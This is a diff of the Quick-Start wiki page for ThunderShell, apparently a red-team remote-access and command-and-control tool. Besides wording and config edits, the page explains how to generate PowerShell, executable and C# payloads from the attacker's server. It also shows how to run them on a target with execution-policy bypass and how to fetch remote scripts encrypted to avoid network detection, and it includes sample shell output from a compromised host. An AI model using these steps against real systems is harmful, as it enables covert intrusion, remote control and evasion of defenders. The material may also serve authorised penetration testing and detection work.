@@ -2,13 +2,13 @@
 
 1. [Installation](https://github.com/Mr-Un1k0d3r/ThunderShell/wiki/Quick-Start#1-installation)
 2. [Configuration](https://github.com/Mr-Un1k0d3r/ThunderShell/wiki/Quick-Start#2-configuration)
-   * [HTTPS Configuration](https://github.com/Mr-Un1k0d3r/ThunderShell/wiki/Quick-Start#https-configuration)
-3. [Starting The Server](https://github.com/Mr-Un1k0d3r/ThunderShell/wiki/Quick-Start#3-starting-the-server)
+   * [HTTPS configuration](https://github.com/Mr-Un1k0d3r/ThunderShell/wiki/Quick-Start#https-configuration)
+3. [Starting the server](https://github.com/Mr-Un1k0d3r/ThunderShell/wiki/Quick-Start#3-starting-the-server)
 4. [Using ThunderShell](https://github.com/Mr-Un1k0d3r/ThunderShell/wiki/Quick-Start#4-using-thundershell)
-   * [Generating Payloads](https://github.com/Mr-Un1k0d3r/ThunderShell/wiki/Quick-Start#generating-payloads)
-   * [Getting A Shell](https://github.com/Mr-Un1k0d3r/ThunderShell/wiki/Quick-Start#getting-a-shell)
-   * [Using The CLI](https://github.com/Mr-Un1k0d3r/ThunderShell/wiki/Quick-Start#using-the-cli)
-   * [Using The WEB GUI](https://github.com/Mr-Un1k0d3r/ThunderShell/wiki/Quick-Start#using-the-web-gui)
+   * [Generating payloads](https://github.com/Mr-Un1k0d3r/ThunderShell/wiki/Quick-Start#generating-payloads)
+   * [Getting a shell](https://github.com/Mr-Un1k0d3r/ThunderShell/wiki/Quick-Start#getting-a-shell)
+   * [Using the CLI](https://github.com/Mr-Un1k0d3r/ThunderShell/wiki/Quick-Start#using-the-cli)
+   * [Using the web GUI](https://github.com/Mr-Un1k0d3r/ThunderShell/wiki/Quick-Start#using-the-web-gui)
 
 
 ## 1. Installation
@@ -39,23 +39,39 @@ First, the configuration file needs to be configured properly. Here is an exampl
     "aliases": {
         "myalias": ""
     },
-    "callback-url": "http://192.168.0.3:8443/",
+    "callback-url": "http://192.168.197.131:8080",
     "cli-sync-delay": 5,
-    "gui-host": "127.0.0.1",
-    "gui-port": 13337,
+    "debug-mode": "off",
+    "encryption-key": "PppEWCIgXbsepIwnuRIHtQLC",
+    "gui-font-family": "\"Trebuchet MS\", Helvetica, sans-serif",
+    "gui-font-size": "0.35cm",
+    "gui-host": "192.168.197.131",
+    "gui-https-cert-path": "cert.pem",
+    "gui-https-enabled": "off",
+    "gui-port": "13337",
     "http-default-404": "default.html",
     "http-download-path": "cat.png",
-    "http-host": "192.168.0.3",
-    "http-port": 8443,
+    "http-host": "192.168.197.131",
+    "http-port": 8080,
     "http-profile": "profile.json",
     "http-server": "Microsoft-IIS/7.5",
     "https-cert-path": "cert.pem",
-    "gui-https-cert-path": "gui-cert.pem",
-    "https-enabled": "on",
-    "gui-https-enabled": "on",
+    "https-enabled": "off",
     "max-output-timeout": 5,
+    "notify-email-password": "password",
+    "notify-email-server": "smtp.gmail.com",
+    "notify-email-server-port": 587,
+    "notify-email-server-tls": "on",
+    "notify-email-subject": "New Shell Callback",
+    "notify-email-username": "",
+    "notify-list": [
+        "mr.un1k0d3r@gmail.com",
+        ""
+    ],
+    "notify-new-shell": "off",
     "redis-host": "localhost",
-    "redis-port": 6379
+    "redis-port": 6379,
+    "server-password": "YaWNdpwplLwycqWQDCyruhAFsYjWjnBA"
 }
 ```
 
@@ -74,7 +90,7 @@ If `gui-https-enabled` is `on`, `gui-https-cert-path` must point to a PEM file w
 -----END CERTIFICATE-----
 ```
 
-## 3. Starting The Server
+## 3. Starting the server
 
 The server, including the web interface, are started from the CLI:
 
@@ -86,7 +102,7 @@ $ python3 ThunderShell.py default.json MrUn1k0d3r
 
 ## 4. Using ThunderShell
 
-### Generating Payloads
+### Generating payloads
 
 Currently ThunderShell supports:
 
@@ -100,7 +116,7 @@ Note that the default option is powershell `ps`
 ThunderShell generates payloads through the web interface. The endpoint is defined by the `http-download-path` variable.
 Based on the configuration file, to generate a payload simply browse to:
 ```
-http://192.168.0.3:8443/cat.png
+http://192.168.0.3:8080/cat.png
 ```
 
 The endpoint supports several options that can be fetch using the following URL `http://192.168.0.3:8443/cat.png/<type>/<delay>/`
@@ -109,12 +125,12 @@ The endpoint supports several options that can be fetch using the following URL 
 
 The endpoint is also responsible of setting the callback URL based on the `callback-url` defined in the configuration. You can have a proxy in front of your server that have a different URL.
 
-### Getting A Shell
+### Getting a shell
 
 There are several way of executing the RAT on the target. One simple example is to use powershell:
 
 ```
-http://192.168.0.3:8443/cat.png/ps/
+http://192.168.0.3:8080/cat.png/ps/
 ```
 
 Once the file is saved. Execute it using the following command
@@ -126,15 +142,15 @@ powershell -exec bypass import-module .\file.ps1
 The executable can be downloaded directly
 
 ```
-http://192.168.0.3:8443/cat.png/exe/
+http://192.168.0.3:8080/cat.png/exe/
 ```
 
 The raw C# data can be downloaded and modified manually
 ```
-http://192.168.0.3:8443/cat.png/cs/
+http://192.168.0.3:8080/cat.png/cs/
 ```
 
-### Using The CLI
+### Using the CLI
 The example below executes Windows and Powershell commmands directly without invoking `powershell.exe`. The `fetch` command is used to obfuscate the powershell script. The server will download the data from the link specified, then encrypt it using the RC4 key and send it to the client. The client will then perform decryption and execute the code avoiding network detection.
 
 ```
@@ -285,6 +301,6 @@ URL=http://go.microsoft.com/fwlink/p/?LinkId=255142
 (DESKTOP-2JKIANV DESKTOP-2JKIANV\admin)>>>
 ```
 
-### Using The WEB GUI
-COMING SOON
+### Using the web GUI
+Coming soon.
 
